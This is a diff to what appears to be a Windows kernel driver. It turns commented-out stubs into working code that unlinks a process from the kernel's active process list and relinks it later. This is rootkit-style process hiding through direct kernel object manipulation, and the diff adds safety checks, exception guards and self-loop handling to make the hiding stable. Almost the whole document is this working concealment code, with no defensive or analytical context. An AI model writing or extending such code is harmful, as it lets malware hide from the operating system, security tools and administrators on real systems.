@@ -436,23 +436,65 @@ static BOOLEAN ResolveProcessOffsets()
 
 static VOID UnlinkProcessEntry(PPROCESS_ENTRY Entry)
 {
-	//LIST_ENTRY* links = (LIST_ENTRY*)((PUCHAR)Entry->Process + g_ActiveProcessLinksOffset);
+	LIST_ENTRY* links = (LIST_ENTRY*)((PUCHAR)Entry->Process + g_ActiveProcessLinksOffset);
+	LIST_ENTRY* forward;
+	LIST_ENTRY* backward;
 
-	//links->Blink->Flink = links->Flink;
-	//links->Flink->Blink = links->Blink;
-	Entry->Hidden = true;
+	__try
+	{
+		forward = links->Flink;
+		backward = links->Blink;
+
+		if (forward == links || backward == links)
+			return;
+
+		// both neighbours must still agree we are in the list, otherwise the
+		// kernel is mid-removal and we would write stale pointers
+		if (forward->Blink != links || backward->Flink != links)
+			return;
+
+		forward->Blink = backward;
+		backward->Flink = forward;
+
+		// self loop: a later RemoveEntryList from the exit path becomes a no-op
+		links->Flink = links;
+		links->Blink = links;
+
+		Entry->Hidden = true;
+	}
+	__except (EXCEPTION_EXECUTE_HANDLER)
+	{
+	}
 }
 
 static VOID RelinkProcessEntry(PPROCESS_ENTRY Entry)
 {
-	//LIST_ENTRY* links = (LIST_ENTRY*)((PUCHAR)Entry->Process + g_ActiveProcessLinksOffset);
-	//LIST_ENTRY* head = g_PsActiveProcessHead;
+	LIST_ENTRY* links = (LIST_ENTRY*)((PUCHAR)Entry->Process + g_ActiveProcessLinksOffset);
+	LIST_ENTRY* head = g_PsActiveProcessHead;
+	LIST_ENTRY* first;
 
-	//links->Flink = head->Flink;
-	//links->Blink = head;
-	//head->Flink->Blink = links;
-	//head->Flink = links;
 	Entry->Hidden = false;
+
+	if (head == nullptr)
+		return;
+
+	__try
+	{
+		// only if still detached
+		if (links->Flink != links)
+			return;
+
+		// reinsert at the head instead of at the saved neighbours, which may
+		// have exited while the process was hidden
+		first = head->Flink;
+		links->Flink = first;
+		links->Blink = head;
+		first->Blink = links;
+		head->Flink = links;
+	}
+	__except (EXCEPTION_EXECUTE_HANDLER)
+	{
+	}
 }
 
 static VOID NTAPI ProcessNotifyRoutine(HANDLE ParentId, HANDLE ProcessId, BOOLEAN Create)
@@ -477,7 +519,7 @@ static VOID NTAPI ProcessNotifyRoutine(HANDLE ParentId, HANDLE ProcessId, BOOLEA
 
 			if (g_ProcessEntries[i].Hidden)
 			{
-				RelinkProcessEntry(&g_ProcessEntries[i]);
+				// kernel has already unlinked the dying process; only the record goes
 				bHidden = true;
 			}
 
